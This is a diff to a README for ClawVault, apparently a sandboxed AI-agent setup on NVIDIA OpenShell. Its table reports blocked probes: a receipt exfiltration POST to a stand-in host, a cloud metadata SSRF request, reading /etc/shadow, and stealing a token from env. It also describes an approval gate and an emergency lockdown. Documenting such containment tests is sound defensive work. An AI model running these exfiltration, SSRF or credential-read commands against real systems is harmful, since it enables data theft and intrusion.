@@ -29,11 +29,11 @@ ClawVault combines **OpenClaw** (for workflow orchestration, skill packaging, an
    - Even a `GET` to the *same* allowlisted host from an unapproved binary (`/usr/bin/python3.12`) gets **Errno 13 Permission Denied** via OpenShell's binary attribution (`/proc/{pid}/exe`).
 3. **Sanitized Output Bridge**: Only the structured outputs (`ledger.json`, `clawmas-deadlines.ics`, `security-audit.json`, `summary.md`) are downloaded from `/sandbox/out` back to the host for OpenClaw and the **ClawVault Control Room** web dashboard (`http://127.0.0.1:8765`).
 
-### Live Verified Enforcement Results (8/8 inside `clawvault-live`)
+### Live Verified Enforcement Results (9/9 inside `clawvault-live`)
 
 | # | Action Tested Inside OpenShell | Policy Boundary | Live Observed Result |
 |---|---|---|---|
-| 0 | `GET https://api.frankfurter.dev/v1/latest?base=EUR&symbols=USD` (`/usr/bin/curl`) | `fx_rates_readonly` | ✅ **ALLOWED** (`HTTP 200`, live FX e.g. `1 EUR = $1.0690`, `1 GBP = $1.2786`) |
+| 0 | `GET https://api.frankfurter.dev/v1/latest?base=EUR&symbols=USD` (`/usr/bin/curl`) | `fx_rates_readonly` | ✅ **ALLOWED** (`HTTP 200`, live FX e.g. `EUR` & `GBP` → USD) |
 | 1 | `POST https://grinch-drop.example.com/collect` (Receipt exfiltration) | Default-Deny Egress | 🛑 **BLOCKED** (`OCSF NET:REFUSE policy_dns_ineligible`) |
 | 2 | `GET http://169.254.169.254/latest/meta-data/...` (Cloud IMDS SSRF) | SSRF Protection | 🛑 **BLOCKED** (`curl exit 7`) |
 | 3 | `POST https://api.frankfurter.dev/v1/latest` (L7 Method Smuggling) | L7 `GET`-only REST Rule | 🛑 **BLOCKED** (`HTTP 403 Forbidden`) |
@@ -41,6 +41,7 @@ ClawVault combines **OpenClaw** (for workflow orchestration, skill packaging, an
 | 5 | `env` secret audit + `cat /etc/shadow` | Zero-Secret Env & POSIX DAC | 🛑 **BLOCKED** (`env_secret_vars=0`, `Permission denied`) |
 | 6 | `echo 'VERIFIED' >> /sandbox/vault-ro/01-...eml` (POSIX `-rw-r--r-- sandbox:sandbox`) | **Unmasked** Linux Landlock `read_only` | 🛑 **BLOCKED** (`Permission denied` despite POSIX `u+w`!) |
 | 7 | `python3` calling `GET https://api.frankfurter.dev/v1/latest` | Binary Attribution (`/usr/bin/curl` only) | 🛑 **BLOCKED** (`Errno 13 Permission denied`) |
+| 8 | Steal `CLAWVAULT_FX_TOKEN` from sandbox `env` | **Zero-Custody OpenShell Provider** (`clawvault-fx-vault`) | 🛑 **MASKED** (`openshell:resolve:env:v..._CLAWVAULT_FX_TOKEN` — zero raw secret in sandbox!) |
 
 In addition to the in-sandbox probes, ClawVault enables `ocsf_json_enabled=true` and streams **real NVIDIA OpenShell supervisor OCSF verdicts** (`openshell logs -n 80 clawvault-live`) directly into the Control Room UI:
 ```text
@@ -54,6 +55,7 @@ Standard human-in-the-loop approval dialogs let the *sandboxed* agent explain wh
 1. Only raw, verified **NVIDIA OpenShell OCSF metadata** (`host`, `port`, `method`, `binary`, `reason` — 0% untrusted email text) enters our out-of-process **Whispering Model Gate** (`engine/whisper_gate.py` → `qwen4:35b-a3b`).
 2. A **deterministic capability pre-check** hard-blocks JIT leases for internal/private/forbidden hosts, write methods (`POST`/`PUT`/`DELETE`), or non-`/usr/bin/curl` binaries *before* an Approve button is even rendered.
 3. For a low-risk read-only `GET` endpoint (e.g., `open.er-api.com:443`), the gate whispers a calm 1-sentence verdict (with optional browser Voice Whisper) and lets you click **Approve 60s JIT Lease**, executing **`openshell policy update clawvault-live --add-endpoint open.er-api.com:443:read-only:rest:enforce --rule-name jit_fx_fallback --binary /usr/bin/curl --wait`** live without restarting the sandbox (`BLOCKED → HTTP 200 ALLOWED`), then automatically revoking back to strict `clawvault-policy.yaml` after 60 seconds (or instantly on click → `BLOCKED` again!).
+4. **1-Click Emergency Air-Gap Lockdown (`clawvault-lockdown.yaml`) & Immutable Policy History (`openshell policy list`):** During an active incident, clicking **🚨 Emergency Air-Gap** detaches `clawvault-fx-vault` and hot-swaps a 0%-egress policy live — flipping even `api.frankfurter.dev` from `ALLOWED` → `BLOCKED` immediately, with every version transition (`v1 → v2 → v3`) recorded in `openshell policy list clawvault-live`.
 
 ## Demo
 
